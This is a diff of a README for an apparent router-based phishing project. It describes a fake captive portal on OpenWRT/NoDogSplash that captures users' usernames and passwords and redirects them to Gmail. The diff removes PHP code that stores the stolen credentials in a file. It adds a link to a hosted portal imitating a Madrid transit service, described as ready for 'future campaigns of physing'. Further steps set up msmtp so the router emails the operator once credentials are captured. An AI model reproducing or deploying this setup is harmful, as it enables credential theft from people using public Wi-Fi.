@@ -71,23 +71,21 @@ Writing to archive:
 
 ![Gmail redirection](https://github.com/pollonegro/Lan-Dropbox/blob/master/img/cap-gmail1.png)
 
+In one hand...
+This page is served from the NoDogSplash server (/etc/nodegsplash/htdocs/) using port 2050. After a user enters their credentials and sends them, `location` redirects the user to gmail.com. As an example, I want to store the credentials in the router and send me an email to notify me once the credentials have been captured.
 
-This presentation page is served from the NoDogSplash server (/etc/nodegsplash/htdocs/) using port 2050. After a user enters their credentials and sends them, window.location redirects the user to capture.php that is served from the default value of OpenWRT uHTTPd server (/www/) on port 80. Sending credentials to our capture.php page now gives us the ability to use PHP to perform the actions we want. As an example, I want to store the credentials in the router and send me an email to notify me once the credentials have been captured.
+On the other hand...
+It has been implemented online to cover the possibility of future campaigns of physing:
 
-### C - To write to a local file I use the PHP fwrite function:
-```console
-$username = $_GET["username"];
-$password = $_GET["password"];
-$redir = "http://192.168.0.1/splash_error.html";
-$file = fopen("stored.txt", "a");
-fwrite($file, "Username: " . $username . "\n" . "Password: " . $password . "\n\n");
-fclose($file);
+[Cpacitive Portal online](http://emt-madrid.000webhostapp.com/)
+
+
 ```
-### D - To send an alert by email, install msmtp on the router by executing the command:
+### C - To send an alert by email, install msmtp on the router by executing the command:
 ```console
 opkg install msmtp 
 ```
-### E - Once installed, edit the configuration file /etc/msmtprc to include mail host information:
+### D - Once installed, edit the configuration file /etc/msmtprc to include mail host information:
 ![](https://github.com/pollonegro/Lan-Dropbox/blob/master/img/mail.png)
 
 The `php.ini` file must be edited to include the `sendmail_path = "/usr/bin/msmtp -C /etc/msmtprc` line.
